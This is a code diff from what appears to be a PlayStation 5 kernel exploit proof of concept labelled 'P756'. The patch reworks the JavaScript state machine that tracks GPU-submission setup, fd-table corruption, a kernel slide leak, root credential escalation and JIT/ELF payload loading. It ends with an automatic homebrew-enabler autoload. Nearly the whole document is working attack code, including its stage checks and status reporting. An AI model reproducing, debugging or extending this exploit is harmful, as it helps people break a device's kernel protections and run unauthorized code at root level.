+  p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
+  const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
+  globalThis.PS5_PROBE_SUCCESS = okAll;
+  globalThis.PS5_PROBE_KIND = 'P756';
+  if (okAll) globalThis.PS5_PROBE_MESSAGE = '';
+  else if (!q.exploitReady) globalThis.PS5_PROBE_MESSAGE = (q.stop && q.lastDup < 0) ? 'probe setup failed (early stage / GPU submit)' : ((q.tails && q.tails.length) ? 'tail candidate invalid' : 'tail page missed');
+  else if (q.hitFd < 0) globalThis.PS5_PROBE_MESSAGE = 'tail hit but fd-table target missed';
+  else if (!q.verifyOk) globalThis.PS5_PROBE_MESSAGE = 'verified fd but write check failed';
+  else if (!q.dbgRootFinal) globalThis.PS5_PROBE_MESSAGE = 'root escalation did not finish';
+  else if (!q.jxOk) globalThis.PS5_PROBE_MESSAGE = 'JIT/ELF stage failed';
+  else globalThis.PS5_PROBE_MESSAGE = 'probe incomplete';
+  if (okAll && globalThis.INKJET_UI !== true && globalThis.HEN_AUTO_LOAD !== false) {
+    try { p756HenAutoload(); } catch (e) {}
+  }
+  return okAll;
+}
+
 function poc_done() {
   const v = globalThis.POC_PREV, R = globalThis.POC_ROUND;
   const q = p756;
   const num = (x) => (x === null || x === undefined ? -2 : Number(BigInt.asIntN(64, x)));
   const rv = (tag) => num(v[q.ridx[tag]]);
   if (R === 0) {
-    q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2'); q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
+    const drainActive = Object.values(P756_EXP.drainWrites || {}).reduce((a, b) => a + b, 0) > 0;
+    q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2');
+    q.drainFd = drainActive ? rv('drain_shm') : -1; q.drain2Fd = drainActive ? rv('drain_shm2') : -1;
+    q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
     try {
       const b = read_memory(q.sv, 8, 'P756SV');
       q.sv0 = p756U32(b, 0); q.sv1 = p756U32(b, 4);
     } catch (e) {}
     const err = p756ReadErrno(v, q);
     try { q.pid = Number(BigInt.asIntN(64, v[0])); } catch (e) { q.pid = -1; }
-    p756Sync('P756A', `pid=${q.pid}|gc=${q.gcFd}|shm=${q.shmFd}|xfer=${q.xferFd}|shm2=${q.shm2Fd}|sv=${q.sv0},${q.sv1}|zero=${q.zeroFd}|rtmFd=${q.rtmFd}|err=${err}`);
-    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0) q.stop = true;
+    p756Sync('P756A', `pid=${q.pid}|gc=${q.gcFd}|shm=${q.shmFd}|xfer=${q.xferFd}|shm2=${q.shm2Fd}|drain=${q.drainFd}/${q.drain2Fd}|sv=${q.sv0},${q.sv1}|zero=${q.zeroFd}|rtmFd=${q.rtmFd}|err=${err}`);
+    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || (drainActive && (q.drainFd < 0 || q.drain2Fd < 0)) || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0) q.stop = true;
     return false;
   }
   if (R === 1) {
@@ -1641,24 +1724,25 @@ function poc_done() {
     p756Sync('P756S', rtmInfo);
     const mmP = rv('mmapP'), mmD = rv('mmapDST'), mmC = rv('mmapCMD'), mmS = rv('mmapSRC');
     const zD = rv('zeroDST'), zC = rv('zeroCMD'), zS = rv('zeroSRC'), ml = rv('mlockP');
+    const wAll = rv('wAll');
     const wc = (() => { let t = 0, ok = true; let idx = 0; for (let off = 0; off < P756_PAGES * 0x1c; off += P756_SOCK_CHUNK, idx++) { const len = Math.min(P756_SOCK_CHUNK, P756_PAGES * 0x1c - off); const v = rv('cmdR2w' + idx); if (v !== len) ok = false; t += v > 0 ? v : 0; } return ok ? t : -1; })();
     const rc = (() => { let t = 0, ok = true; let idx = 0; for (let off = 0; off < P756_PAGES * 0x1c; off += P756_SOCK_CHUNK, idx++) { const len = Math.min(P756_SOCK_CHUNK, P756_PAGES * 0x1c - off); const v = rv('cmdR2r' + idx); if (v !== len) ok = false; t += v > 0 ? v : 0; } return ok ? t : -1; })();
     const sub = rv('submitR2'), sl = rv('sleepR2');
     q.firstDup = rv('dupFirst');
     let ctl = 0, patN = 0;
-    const basePatQwords = Math.min(P756_PAGES, P756_BASE_PAGES) * (P756_SZ / 8);
+    const basePatQwords = P756_PAGES * (P756_SZ / 8);
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === basePatQwords) ? 1 : 0; } catch (e) {}
     const err = p756ReadErrno(v, q);
-    p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
-    if (mmP !== P756_P || mmD !== P756_DST || mmC !== P756_CMD || mmS !== P756_SRC || zD !== P756_DST_LEN || zC !== P756_SZ || zS !== P756_SZ || ml !== 0 || wc !== P756_PAGES * 0x1c || rc !== P756_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
+    p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wAll=${wAll}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
+    if (mmP !== P756_P || mmD !== P756_DST || mmC !== P756_CMD || mmS !== P756_SRC || zD !== P756_DST_LEN || zC !== P756_CMD_LEN || zS !== P756_SZ || ml !== 0 || wAll !== P756_PAGES * P756_SZ || wc !== P756_PAGES * 0x1c || rc !== P756_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
     if (!q.stop) p756BuildReadPm4(q.pm4, P756_P, P756_DST + P756_VPLEN);
     return false;
   }
   if (R >= 2 && R <= 7) {
     if (R === 2) {
-      const mmP2 = rv('mmapP2'), ml2 = rv('mlockP2'), err = p756ReadErrno(v, q);
-      p756Sync('P756C', `mmapP2=0x${(mmP2 >>> 0).toString(16)}|mlockP2=${ml2}|err=${err}`);
-      if (mmP2 !== P756_P2 || ml2 !== 0) q.stop = true;
+      const mmP2 = rv('mmapP2'), ml2 = rv('mlockP2'), wAll2 = rv('wAll2'), err = p756ReadErrno(v, q);
+      p756Sync('P756C', `mmapP2=0x${(mmP2 >>> 0).toString(16)}|mlockP2=${ml2}|wAll2=${wAll2}|err=${err}`);
+      if (mmP2 !== P756_P2 || ml2 !== 0 || wAll2 !== P756_PAGES * P756_SZ) q.stop = true;
     }
     return false;
   }
@@ -1674,7 +1758,7 @@ function poc_done() {
     const pdc = rv('mprotectCOW'), pdg = rv('mprotectGPUW'), tr0 = rv('trunc0');
     const pdc2 = rv('mprotectCOW2'), pdg2 = rv('mprotectGPUW2'), tr2b = rv('trunc2');
     const err = p756ReadErrno(v, q);
-    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|reorder=${P756_EXP.reorderR9 ? 1 : 0}|free=${P756_EXP.freeP2First ? 'p2first' : 'pfirst'}|drain=${P756_EXP.drainBytes}|drainPos=${P756_EXP.drainBeforeFree ? 'pre' : 'post'}|err=${err}`);
+    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|reorder=${P756_EXP.reorderR9 ? 1 : 0}|free=${P756_EXP.freeP2First ? 'p2first' : 'pfirst'}|drain=${P756_EXP.drainBytes}|drainW=${Object.values(P756_EXP.drainWrites || {}).reduce((a, b) => a + b, 0)}|split=${P756_EXP.splitFree ? 1 : 0}|d9a=${q.d9aCount || 0}|expDups=${q.expectedDups || 0}|err=${err}`);
     return false;
   }
   if (R >= 10 && R <= 14) return false;
@@ -1686,15 +1770,23 @@ function poc_done() {
     const start = q.firstDup;
     const end = q.lastDup;
     const cnt = end - start + 1;
-    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS);
+    const expectedDups = q.expectedDups || P756_TOTAL_DUPS;
+    q.closeEnabled = (start > 0 && end >= start && cnt === expectedDups);
     q.cleanupCur = start; q.cleanupEnd = end;
     const err = p756ReadErrno(v, q);
-    const mpc2 = -3, mpg2 = -3, tr2 = -3;
-    const note = p756SetupExploit(q, c1, c2, 24, P756_TOTAL_DUPS);
+    const mpc2 = P756_EXP.splitFree ? rv('mprotectCOW2R15') : -3;
+    const mpg2 = P756_EXP.splitFree ? rv('mprotectGPUW2R15') : -3;
+    const tr2 = P756_EXP.splitFree ? rv('trunc2R15') : rv('trunc2');
+    const note = p756SetupExploit(q, c1, c2, 24, expectedDups);
     q.growStart = 0; q.scan2R = 0;
     if (!q.exploitReady) {
-      q.growStart = 16; q.scan2R = 16 + P756_GROW_ROUNDS; q.growAdded = P756_RETRY_ADD_DUPS; q.didGrowRetry = true;
-      q.injStart = 16; q.injN = 0; q.probeR = 990; q.credR = 991; q.rootR = 992; q.staticR = 993; q.postStart = 994;
+      if (P756_EXP.retryBOnTailFail && !P756_EXP.skipNoTailGrow) {
+        q.growStart = 16; q.scan2R = 16 + P756_GROW_ROUNDS; q.growAdded = P756_RETRY_ADD_DUPS; q.didGrowRetry = true;
+        q.injStart = 16; q.injN = 0; q.probeR = 990; q.credR = 991; q.rootR = 992; q.staticR = 993; q.postStart = 994;
+      } else {
+        q.growStart = 0; q.scan2R = 0;
+        q.injStart = 16; q.injN = 0; q.probeR = 16; q.credR = 17; q.rootR = 18; q.staticR = 19; q.postStart = 20;
+      }
     } else {
       q.injStart = 16; q.injN = q.targets.length;
       q.probeR = q.injStart + q.injN;
@@ -1711,7 +1803,8 @@ function poc_done() {
     q.lastDup = q.lastDup + q.growAdded;
     const err = p756ReadErrno(v, q);
     const start = q.firstDup, end = q.lastDup, cnt = end - start + 1;
-    const note = p756SetupExploit(q, c1, c2, 48, P756_RETRY_TOTAL_DUPS);
+    const expectedDups = (q.expectedDups || P756_TOTAL_DUPS) + q.growAdded;
+    const note = p756SetupExploit(q, c1, c2, 48, expectedDups);
     q.growStart = 0; q.scan2R = 0; q.injStart = R + 1;
     q.injN = q.exploitReady ? q.targets.length : 0;
     q.probeR = q.injStart + q.injN;
@@ -2696,15 +2789,15 @@ function poc_done() {
     }
     if (ph === 'cleanup') {
       if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
+      if (q.cleanupInitQueued) q.cleanupInitDone = true;
       const err = p756ReadErrno(v, q);
+      const remaining = q.closeEnabled && q.cleanupCur <= q.cleanupEnd;
+      if (q.cleanupInitDone && !remaining) {
+        if (!q.finalEmitted) { q.finalEmitted = true; p756EmitFinal(q, err); }
+        return true;
+      }
       if (R === P756_ROUNDS - 1) {
-        p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
-        const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
-        globalThis.PS5_PROBE_SUCCESS = okAll;
-        globalThis.PS5_PROBE_KIND = 'P756';
-        if (okAll && globalThis.INKJET_UI !== true && globalThis.HEN_AUTO_LOAD !== false) {
-          try { p756HenAutoload(); } catch (e) {}
-        }
+        if (!q.finalEmitted) { q.finalEmitted = true; p756EmitFinal(q, err); }
         return true;
       }
       return false;
